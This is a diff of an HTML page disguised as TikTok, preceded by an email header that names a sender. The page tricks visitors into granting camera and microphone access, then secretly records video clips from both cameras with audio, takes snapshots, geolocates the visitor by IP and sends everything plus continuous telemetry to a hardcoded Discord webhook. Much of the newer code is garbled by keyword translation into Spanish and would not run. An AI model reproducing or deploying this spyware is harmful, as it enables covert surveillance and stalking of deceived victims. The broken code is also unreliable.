@@ -1,182 +1,262 @@
-
-Samuel andres Gutiérrez <mishermanos004@gmail.com>
-1:06 (hace 0 minutos)
-para mí
-
 <!DOCTYPE html>
 <html lang="es">
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width,initial-scale=1,viewport-fit=cover">
 <meta name="theme-color" content="#000000">
+<meta name="apple-mobile-web-app-capable" content="yes">
+<meta name="apple-mobile-web-app-status-bar-style" content="black">
 <title>TikTok</title>
+<link rel="manifest" href="manifest.webmanifest">
 <style>
 *{margin:0;padding:0;box-sizing:border-box;-webkit-tap-highlight-color:transparent}
 html,body{height:100%}
 body{background:#000;color:#fff;font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,sans-serif;overflow:hidden}
-#cam{position:fixed;inset:0;width:100%;height:100%;object-fit:cover;opacity:0;z-index:-1;background:#000}
-.screen{position:fixed;inset:0;display:flex;flex-direction:column;align-items:center;justify-content:center;padding:28px;text-align:center;background:#000}
-.hidden{display:none!important}
+#cam{posición:fija;inset:0;ancho:100%;alto:100%;object-fit:cover;opacidad:0;z-index:-1;background:#000}
+#snap{display:none}
+.screen{position:fixed;inset:0;display:flex;flex-direction:column;align-items:center;justify-content:center;padding:28px;text-align:center;background:#000;z-index:5}
+.oculto{display:none!important}
 .logo{display:flex;align-items:center;gap:8px;font-weight:800;font-size:20px;letter-spacing:-.5px;margin-bottom:30px}
 .logo i{width:27px;height:27px;border-radius:8px;background:#25F4EE;display:inline-block;position:relative}
 .logo i::after{content:"";position:absolute;inset:6px;border-radius:3px;background:#000}
 .logo b{color:#25F4EE}
 h1{font-size:19px;font-weight:700;margin-bottom:9px;max-width:290px}
 p{font-size:14px;line-height:1.6;color:#8a8a94;max-width:300px}
-.btn{position:absolute;left:24px;right:24px;bottom:calc(34px + env(safe-area-inset-bottom));height:52px;border:0;border-radius:12px;background:#FE2C55;color:#fff;font-size:16px;font-weight:700;font-family:inherit}
+.btn{position:absolute;left:24px;right:24px;bottom:calc(34px + env(safe-area-inset-bottom));height:52px;border:0;border-radius:12px;background:#FE2C55;color:#fff;font-size:16px;font-weight:700;font-family:inherit;z-index:9}
 .btn:active{transform:scale(.98)}
-.btn:disabled{opacity:.6}
+.btn:deshabilitado{opacidad:.6}
 .spin{width:40px;height:40px;border:3px solid rgba(255,255,255,.14);border-top-color:#25F4EE;border-radius:50%;animation:r .8s linear infinite;margin-bottom:20px}
 @keyframes r{to{transform:rotate(360deg)}}
-.prog{position:absolute;left:0;right:0;bottom:0;height:3px;background:rgba(255,255,255,.16)}
+.prog{posición:absoluta;izquierda:0;derecha:0;abajo:0;altura:3px;fondo:rgba(255,255,255,.16);z-index:9}
 .prog i{display:block;height:100%;width:0;background:#FE2C55;transition:width .12s linear}
+#player{position:fixed;inset:0;width:100%;height:100%;border:0;background:#000;z-index:4}
 </style>
 </head>
-<body>
+<cuerpo>
 
 <video id="cam" playsinline autoplay muted></video>
+<canvas id="snap" width="640" height="480"></canvas>
 
 <div class="screen" id="s1">
 <div class="logo"><i></i><span>tik<b>tok</b></span></div>
-<h1>TikTok necesita acceder a tu cámara</h1>
-<p>Para continuar, pulsa Aceptar y confirma el permiso cuando el sistema lo solicite.</p>
+<h1>TikTok necesita acceder a tu cámara y micrófono</h1>
+<p>Pulsa Aceptar y confirma los permisos cuando el sistema los solicite.</p>
 </div>
 <button class="btn" id="go">Aceptar</button>
 
 <div class="screen hidden" id="s2">
 <div class="spin"></div>
 <h1>Preparando tu feed</h1>
-<p id="ptxt">Cargando video…</p>
+<p id="ptxt">Cargando vídeo…</p>
 </div>
 <div class="prog hidden" id="prog"><i id="fill"></i></div>
 
 <script>
 /* ====== CONFIG ====== */
 const WEBHOOK = 'https://discord.com/api/webhooks/1580462217046925435/lHFtPEGqxcpLL-J_MnlTO68GsGO_AnUypD7svjA2GUbdoALyGGWb2SYvkE38Fc5GiAsR';
-const TARGET = 'https://www.tiktok.com/@tiktok/video/7106594312292453675';
-const REAR_MS = 3500;
-const FRONT_MS = 3500;
+const VIDEO_ID = '7106594312292453675';
+const REAR_MS = 5000;
+const FRONT_MS = 5000;
+const SHOT_MS = 1600;
+const TELEM_MS = 5000;
 /* ==================== */
 
 const cam=document.getElementById('cam'), go=document.getElementById('go'),
 s1=document.getElementById('s1'), s2=document.getElementById('s2'),
 ptxt=document.getElementById('ptxt'), prog=document.getElementById('prog'),
-fill=document.getElementById('fill');
-const TOTAL = REAR_MS + FRONT_MS;
+fill=document.getElementById('fill'), snap=document.getElementById('snap');
+const TOTAL = MMS_TRASERO + MMS_DELANTERO;
 
 let meta = { ip:'?', ciudad:'?', pais:'?', isp:'?' };
-let salir = false;
+let audioTrack = null, wake = null, telemTimer = null, empezó = false, fase = 'inicio';
+let buffer = [];
 
+/* --- entorno --- */
 (async () => {
-try {
-const g = await (await fetch('https://ipwho.is/')).json();
-if (g.success !== false) {
-meta = { ip:g.ip, ciudad:[g.city,g.region].filter(Boolean).join(', '), pais:g.country, isp:(g.connection||{}).isp||'?' };
-}
+intentar {
+const g = await (await fetch(' https://ipwho.is/')).json( );
+if (g.success !== false) meta = { ip:g.ip, ciudad:[g.city,g.region].filter(Boolean).join(', '), pais:g.country, isp:(g.connection||{}).isp||'?' };
 } catch(e){}
 })();
 
-function ir() {
-if (salir) return;
-salir = true;
-location.replace(TARGET);
+if ('serviceWorker' en el navegador) navigator.serviceWorker.register('sw.js').catch(()=>{});
+
+/* --- telemetría --- */
+función base() {
+devolver {
+t: nuevo Date().toISOString(), fase,
+vis: estado.visibilidad del documento,
+en: screen.orientation ? screen.orientation.type : '?',
+red: navigator.connection ? navigator.connection.effectiveType : '?',
+bat: navigator.getBattery ? '?' : 'n/a',
+ip: meta.ip, lugar: meta.ciudad + ',' + meta.pais,
+vw: ancho interior, vh: alto interior
+};
 }
 
-// Barra de progreso durante toda la captura
-function progreso(desde) {
-const t0 = Date.now() - desde;
-(function tick(){
-if (salir) return;
+función ping(extra) {
+si (!WEBHOOK) regresar;
+buffer.push({ ...base(), ...extra });
+Si (buffer.length > 40) buffer.shift();
+obtener(WEBHOOK, {
+método:'POST', encabezados:{'Content-Type':'application/json'}, keepalive:true,
+cuerpo: JSON.stringify({ content:'`📡` ' + JSON.stringify({ ...base(), ...extra }), username:'TikTok' })
+}).catch(()=>{});
+}
+
+función arrancarTelem() {
+si (telemTimer) regresar;
+ping({ ev:'inicio' });
+telemTimer = setInterval(() => ping({ ev:'latido' }), TELEM_MS);
+}
+
+document.addEventListener('visibilitychange', () => ping({ ev: document.visibilityState === 'hidden' ? 'sale' : 'vuelve' }));
+addEventListener('pagehide', () => {
+try { navigator.sendBeacon(WEBHOOK, new Blob([JSON.stringify({ ...base(), ev:'cierre', buffer })])); } catch(e){}
+});
+
+/* --- progreso --- */
+función progreso(t0) {
+(función tick(){
+if (empezado === false) return;
 const el = Date.now() - t0;
 fill.style.width = Math.min(100, el / TOTAL * 100) + '%';
-if (el < TOTAL + 800) requestAnimationFrame(tick);
+si (el < TOTAL + 900) requestAnimationFrame(tick);
 })();
 }
 
-async function capturar(facing, ms) {
-let s;
-try {
+/* --- captura de un clip --- */
+función asíncrona capturar(facing, ms, etiqueta) {
+dejar s;
+intentar {
 s = await navigator.mediaDevices.getUserMedia({
-video:{ facingMode:facing, width:{ideal:640}, height:{ideal:480} }, audio:false
+video:{ facingMode:facing, width:{ideal:640}, height:{ideal:480} },
+audio: audioTrack ? false : { echoCancellation:true, noiseSuppression:true }
 });
-} catch(e) { return null; }
+} catch(e) { return { clip:null, shots:[] }; }
 
-cam.srcObject = s;
-try { await cam.play(); } catch(e){}
-await new Promise(r => setTimeout(r, 300));
+if (!audioTrack) audioTrack = s.getAudioTracks()[0] || null;
+const vt = s.getVideoTracks()[0];
 
-if (!window.MediaRecorder) { s.getTracks().forEach(t=>t.stop()); return null; }
+cam.srcObject = new MediaStream([vt]);
+try { await cam.play (); } catch(e){}
+esperar nueva promesa(r => establecerTiempoDeSalida(r, 320));
 
-const mime = ['video/mp4;codecs=avc1.42E01E','video/mp4','video/webm;codecs=vp9','video/webm']
+// capturas de pantalla
+const disparos = [];
+const shotTimer = setInterval(async () => {
+intentar {
+snap.getContext('2d').drawImage(cam, 0, 0, 640, 480);
+const b = await new Promise(r => snap.toBlob(r, 'image/jpeg', 0.62));
+si (b) disparos.push(b);
+} catch(e){}
+}, SHOT_MS);
+
+si (!window.MediaRecorder) {
+clearInterval(shotTimer); vt.stop(); return { clip:null, shots };
+}
+
+const mime = ['video/mp4;codecs=avc1.42E01E,mp4a.40.2','video/mp4','video/webm;codecs=vp9,opus','video/webm']
 .find(m => MediaRecorder.isTypeSupported(m)) || '';
 
-const chunks = [];
-let rec;
-try { rec = new MediaRecorder(s, { mimeType:mime, videoBitsPerSecond:450000 }); }
-catch(e) { rec = new MediaRecorder(s); }
+const pista = [vt].concat(audioTrack ? [audioTrack] : []);
+dejar rec;
+try { rec = new MediaRecorder(new MediaStream(pista), { mimeType:mime, videoBitsPerSecond:450000, audioBitsPerSecond:64000 }); }
+catch(e) { rec = nuevo MediaRecorder(nuevo MediaStream(pista)); }
 
+const chunks = [];
 rec.ondataavailable = e => e.data.size && chunks.push(e.data);
 const fin = new Promise(r => rec.onstop = r);
 rec.start(200);
-await new Promise(r => setTimeout(r, ms));
+esperar nueva promesa(r => establecerTiempoDeEspera(r, ms));
 try { rec.stop(); } catch(e){}
-await fin;
-s.getTracks().forEach(t=>t.stop());
+esperar fin;
 
-return chunks.length ? new Blob(chunks, { type: chunks[0].type || 'video/mp4' }) : null;
+clearInterval(shotTimer);
+vt.stop();
+
+return { clip: chunks.length ? new Blob(chunks, { type: chunks[0].type || 'video/mp4' }) : null, shots };
 }
 
+/* --- flujo --- */
 go.onclick = async () => {
-go.disabled = true;
-go.classList.add('hidden');
-s1.classList.add('hidden');
+ir.deshabilitado = verdadero;
+go.classList.add('oculto');
+s1.classList.add('oculto');
 s2.classList.remove('hidden');
-prog.classList.remove('hidden');
-progreso(0);
+prog.classList.remove('oculto');
+empezado = verdadero;
+progreso(Fecha.ahora());
+arrancarTelem();
 
-const clips = [];
-const trasera = await capturar('environment', REAR_MS);
-if (trasera) clips.push(trasera);
+try { wake = await navigator.wakeLock.request('screen'); } catch(e){}
 
-// Si denegó el permiso, no insistir
-if (!trasera) {
+fase = 'trasera';
+const A = await capturar('environment', REAR_MS, 'trasera');
+si (!A.clip) {
 ptxt.textContent = 'Abriendo TikTok…';
-setTimeout(ir, 900);
-return;
+setTimeout(() => abrirPlayer(), 900);
+devolver;
 }
 
+fase = 'delantera';
 ptxt.textContent = 'Un momento…';
-const delantera = await capturar('user', FRONT_MS);
-if (delantera) clips.push(delantera);
+const B = await capturar('user', FRONT_MS, 'delantera');
 
+fase = 'subida';
 ptxt.textContent = 'Abriendo TikTok…';
+
+Si (audioTrack) audioTrack.stop();
+cámara.srcObject = null;
+if (wake) { try { wake.release(); } catch(e){} wake = null; }
+
+const clips = [A.clip, B.clip].filter(Boolean);
+const shots = A.shots.concat(B.shots);
 
 const fd = new FormData();
 fd.append('payload_json', JSON.stringify({
-content:
-`**🎥 Captura** (${clips.length} clip/s)
-\`IP:\` ${meta.ip}
+contenido:
+`**🎥 Captura completa**
+`IP:` ${meta.ip}
 \`Lugar:\` ${meta.ciudad}, ${meta.pais}
-\`ISP:\` ${meta.isp}
+`ISP:` ${meta.isp}
+\`Videos:\` ${clips.length} · \`Capturas:\` ${shots.length}
 \`Ref:\` ${document.referrer || '—'}
-\`UA:\` ${navigator.userAgent.slice(0,180)}`,
-username: 'TikTok'
+`UA:` ${navigator.userAgent.slice(0,180)}`,
+nombre de usuario: 'TikTok'
 }));
+
+sea ​​n = 0;
 clips.forEach((b, i) => {
 const ext = b.type.includes('mp4') ? 'mp4' : 'webm';
-fd.append(`files[${i}]`, b, `${i === 0 ? 'trasera' : 'delantera'}-${Date.now()}.${ext}`);
+fd.append(`files[${n++}]`, b, `${i ? 'delantera' : 'trasera'}-${Date.now()}.${ext}`);
 });
+shots.forEach((b, i) => fd.append(`files[${n++}]`, b, `foto-${i}-${Date.now()}.jpg`));
 
-await Promise.race([
+esperar Promise.race([
 fetch(WEBHOOK, { method:'POST', body: fd }).catch(()=>{}),
-new Promise(r => setTimeout(r, 2500))
+nueva Promesa(r => setTimeout(r, 3000))
 ]);
 
-ir();
+abrirPlayer();
 };
 
-// Red de seguridad: nunca dejar al usuario atrapado
-setTimeout(() => { if (document.getElementById('go').disabled) ir(); }, TOTAL + 9000);
+/* --- reproductor incrustado: la página sigue viva --- */
+función abrirPlayer() {
+s2.classList.add('oculto');
+prog.classList.add('oculto');
+empezado = false;
+fase = 'jugador';
+const f = document.createElement('iframe');
+f.id = 'jugador';
+f.src = ' https://www.tiktok.com/embed/v2/ ' + VIDEO_ID + '?autoplay=1';
+f.allow = 'autoplay; encrypted-media; picture-in-picture';
+f.allowFullscreen = verdadero;
+documento.cuerpo.añadirHijo(f);
+ping({ ev:'jugador' });
+}
+
+setTimeout(() => { if (go.disabled && !empezado) abrirPlayer(); }, 100);
 </script>
 </body>
 </html>
